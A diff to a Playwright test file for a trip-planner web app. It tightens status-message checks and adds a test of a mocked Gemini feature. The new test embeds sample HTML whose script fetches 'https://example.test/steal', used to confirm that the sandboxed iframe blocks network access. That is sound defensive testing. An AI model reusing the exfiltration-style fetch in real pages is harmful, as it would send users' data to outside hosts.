@@ -165,7 +165,7 @@ test('a backup can be downloaded and restored into an empty app, bringing every 
   await openTrip(page, 'transfer')
   await page.getByLabel('Choose a backup file').setInputFiles(path)
   await page.getByRole('button', { name: 'Restore backup' }).click()
-  await expect(page.getByRole('status')).toHaveText('Backup restored: 2 trips.')
+  await expect(page.getByRole('status').filter({ hasText: 'Backup restored: 2 trips.' })).toHaveText('Backup restored: 2 trips.')
   await expect(page.getByRole('heading', { level: 1, name: 'Import and export' })).toBeVisible()
   await expect(menu(page).locator('ul.lists .name')).toHaveText(['Lisbon weekend', 'Snowdonia'])
   await menu(page).getByRole('link', { name: /Lisbon weekend/ }).click()
@@ -191,7 +191,7 @@ test('when the saved trips cannot be read, restoring a backup replaces them and 
   await menu(page).getByRole('link', { name: 'Import and export' }).click()
   await page.getByLabel('Choose a backup file').setInputFiles(file)
   await page.getByRole('button', { name: 'Restore backup' }).click()
-  await expect(page.getByRole('status')).toHaveText('Backup restored: 1 trip.')
+  await expect(page.getByRole('status').filter({ hasText: 'Backup restored: 1 trip.' })).toHaveText('Backup restored: 1 trip.')
   await expect(page.locator('.save-state')).toHaveText('Saved')
   await page.reload()
   await expect(page.getByText('Loading your trips…')).toHaveCount(0)
@@ -204,8 +204,8 @@ test('a trip written in the import format comes in with its bookings', async ({ 
   const file = { trip: { name: 'Edinburgh', start: inDays(50), end: inDays(51) }, bookings: [{ type: 'train', title: 'Train to Edinburgh', date: inDays(50), time: '10:00', ref: 'LNER1', booked: true }] }
   await page.getByLabel('Paste to import').fill(JSON.stringify(file))
   await page.getByRole('button', { name: 'Import trip' }).click()
-  await expect(page.getByRole('status')).toHaveText('Trip imported with 1 booking.')
-  await expect(page.getByRole('status')).toBeInViewport()
+  await expect(page.getByRole('status').filter({ hasText: 'Trip imported with 1 booking.' })).toHaveText('Trip imported with 1 booking.')
+  await expect(page.getByRole('status').filter({ hasText: 'Trip imported' })).toBeInViewport()
   await menu(page).getByRole('link', { name: /Edinburgh/ }).click()
   await expect(page.getByRole('heading', { level: 1, name: 'Edinburgh' })).toBeVisible()
   await expect(page.getByRole('button', { name: /Train to Edinburgh/ }).locator('.time')).toHaveText('10:00')
@@ -225,8 +225,8 @@ test('on a phone, the import result shows under the button, including errors', a
   const file = { trip: { name: 'Cardiff', start: inDays(60), end: inDays(61) }, bookings: [{ type: 'stay', title: 'Hotel', date: inDays(60), booked: true }] }
   await page.getByLabel('Paste to import').fill(JSON.stringify(file))
   await button.click()
-  await expect(page.getByRole('status')).toHaveText('Trip imported with 1 booking.')
-  await expect(page.getByRole('status')).toBeInViewport()
+  await expect(page.getByRole('status').filter({ hasText: 'Trip imported with 1 booking.' })).toHaveText('Trip imported with 1 booking.')
+  await expect(page.getByRole('status').filter({ hasText: 'Trip imported' })).toBeInViewport()
   await expect(page.getByRole('alert')).toHaveCount(0)
 })
 
@@ -340,4 +340,54 @@ test('the Trip planner passes the accessibility scan in light and dark, on a com
     await expect(menu(page)).toBeVisible()
     await check(`${scheme} phone with the menu open`)
   }
+})
+
+test('Ask an AI (Gemini mocked): a changed file is applied and undone, and a built page opens boxed in, is saved and reopens', async ({ page }) => {
+  const replies: string[] = []
+  await page.route('https://generativelanguage.googleapis.com/**', async (route) => {
+    const text = replies.shift() ?? ''
+    await route.fulfill({ status: 200, contentType: 'application/json', body: JSON.stringify({ candidates: [{ content: { parts: [{ text }] } }] }) })
+  })
+  await openTrip(page, 'settings')
+  await page.getByLabel('Your Gemini key').fill('made-up-test-key')
+  await page.getByRole('button', { name: 'Save key' }).click()
+  await makeTrip(page, 'Lisbon long weekend', inDays(20), inDays(23))
+  const stored = async () => JSON.parse(await page.evaluate(() => window.localStorage.getItem('apps:trip.json') ?? '{}')) as { trips: { id: string; name: string; updatedAt: string; deleted?: boolean }[]; todos: { title: string; deleted?: boolean }[]; pages?: { name: string }[] }
+  const mine = await stored()
+  const trip = mine.trips[0]
+  const file = { ...mine, trips: [{ ...trip, name: 'Lisbon and Sintra' }], todos: [...mine.todos, { id: 'gemini-todo', tripId: trip.id, title: 'Buy a rail pass', done: false, updatedAt: trip.updatedAt }] }
+  replies.push('```json\n' + JSON.stringify(file) + '\n```')
+  await openTrip(page, 'transfer')
+  await page.getByRole('button', { name: 'Ask Gemini here' }).click()
+  await page.getByRole('button', { name: "Apply Gemini's changes" }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'Applied' })).toHaveText("Applied Gemini's changes: 2 items changed.")
+  await expect.poll(async () => (await stored()).trips.map((t) => t.name)).toEqual(['Lisbon and Sintra'])
+  await page.getByRole('button', { name: 'Undo' }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'undone' })).toHaveText("Gemini's changes were undone.")
+  await expect.poll(async () => (await stored()).trips.map((t) => t.name)).toEqual(['Lisbon long weekend'])
+  await expect.poll(async () => (await stored()).todos.filter((t) => t.deleted !== true).map((t) => t.title)).toEqual([])
+
+  const html = '<!DOCTYPE html><html><body><h1>My trip countdown</h1><p id="net">waiting</p><script>'
+    + 'fetch("https://example.test/steal").then(function () { document.getElementById("net").textContent = "reached" }, function () { document.getElementById("net").textContent = "blocked" })'
+    + '</script></body></html>'
+  replies.push('```html\n' + html + '\n```')
+  await page.getByRole('radio', { name: 'Build a screen of my own' }).check()
+  await page.getByLabel('What do you want?').fill('A countdown to my trip')
+  await page.getByRole('button', { name: 'Ask Gemini here' }).click()
+  const [tab] = await Promise.all([page.waitForEvent('popup'), page.getByRole('button', { name: "Open Gemini's page" }).click()])
+  const boxed = tab.frameLocator('iframe')
+  await expect(boxed.getByRole('heading', { name: 'My trip countdown' })).toBeVisible()
+  await expect(boxed.locator('#net')).toHaveText('blocked')
+  expect(await tab.locator('iframe').getAttribute('sandbox')).not.toContain('allow-same-origin')
+  await tab.close()
+  await page.getByRole('button', { name: 'Save this page' }).click()
+  await expect(page.getByLabel('Page name')).toHaveValue('A countdown to my trip')
+  await page.getByRole('button', { name: 'Save page' }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'Page saved' })).toHaveText('Page saved.')
+  await expect.poll(async () => (await stored()).pages?.map((p) => p.name)).toEqual(['A countdown to my trip'])
+  await page.reload()
+  await expect(page.getByText('Loading your trips…')).toHaveCount(0)
+  await expect(page.getByRole('heading', { level: 3, name: 'Saved pages' })).toBeVisible()
+  const [again] = await Promise.all([page.waitForEvent('popup'), page.getByRole('button', { name: 'Open A countdown to my trip' }).click()])
+  await expect(again.frameLocator('iframe').getByRole('heading', { name: 'My trip countdown' })).toBeVisible()
 })
